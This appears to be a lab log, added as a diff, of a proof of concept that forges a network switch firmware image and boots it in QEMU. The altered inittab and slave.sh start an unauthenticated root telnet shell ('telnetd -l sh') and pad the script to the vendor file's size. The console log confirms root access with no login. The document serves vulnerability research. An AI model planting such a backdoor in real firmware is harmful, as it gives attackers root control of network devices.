@@ -1,0 +1,34 @@
+VM       : qemu-system-arm, 10.2.1 (Debian 1:10.2.1+ds-1ubuntu3.3), tcg, cortex-a15, 768M, -M virt
+guest    : initramfs of the forged image, 304 entries, root.cpio sha256 ecea2c7687cf8dea + /lab/start
+image    : SNR-S2990X-24FQ_R1.0_forged.img (21142951 bytes) sha256 1ea86495d26b102e
+scenario : vendor /init and vendor /etc/init.sh as they are in the forged image
+kernel   : Linux 6.12 BE8 built in the Codex pass (virt-be.zImage sha256 be0d53396c80eb67)
+boot     : "ATTACKER-IMAGE-RAN" on the serial console 16.8 s after QEMU start
+forged    : only two files of the stock initramfs differ (forge_image.py), as extracted by unpack_fw.py:
+  etc/inittab      ::sysinit:/etc/init.sh
+  etc/inittab      console::respawn:-/bin/sh
+  etc/inittab      ::once:/etc/slave.sh
+  etc/slave.sh:1   #!/bin/sh
+  etc/slave.sh:2   # B09-25 PoC: attacker-controlled file inside a forged nos.img (replaces the vendor /etc/slave.sh)
+  etc/slave.sh:3   echo "ATTACKER-IMAGE-RAN uid=$(id -u) host=$(uname -n)"
+  etc/slave.sh:4   echo "forged by the B09-25 PoC" > /tmp/b0925_attacker_marker
+  etc/slave.sh:5   telnetd -l sh -p 2323
+  etc/slave.sh:6   exit 0
+  etc/slave.sh:7    ########... (311 "#" characters keep the size of the vendor script)
+console   : vendor boot, then the attacker script run by init (::once):
+  | insmod: can't insert '/lib/modules/gpio_kernel.ko': invalid module format
+  | [   15.934210] cpld_kernel: version magic '4.4.39-svn147799 SMP preempt mod_unload ARMv7 p2v8 ' should be '6.1
+  | insmod: can't insert '/lib/modules/cpld_kernel.ko': invalid module format
+  | ATTACKER-IMAGE-RAN uid=0 host=(none)
+  | mknod: /dev/cpld: File exists
+  | cpld init error!
+  | cpld init fail:-1!
+  | mknod: /dev/intdrv: File exists
+marker    : "ATTACKER-IMAGE-RAN uid=0" on the console 19.9 s after QEMU start
+PoC       : host telnet client -> 127.0.0.1:23232 = guest 2323 (telnetd -l sh started by the attacker script)
+  | / # id; cat /tmp/b0925_attacker_marker; echo FORGED_DONE
+  | uid=0 gid=0
+  | forged by the B09-25 PoC
+  | FORGED_DONE
+  login/password prompts seen: 0   "uid=0" seen: True   marker file seen: True
+finished  : total 27.1 s
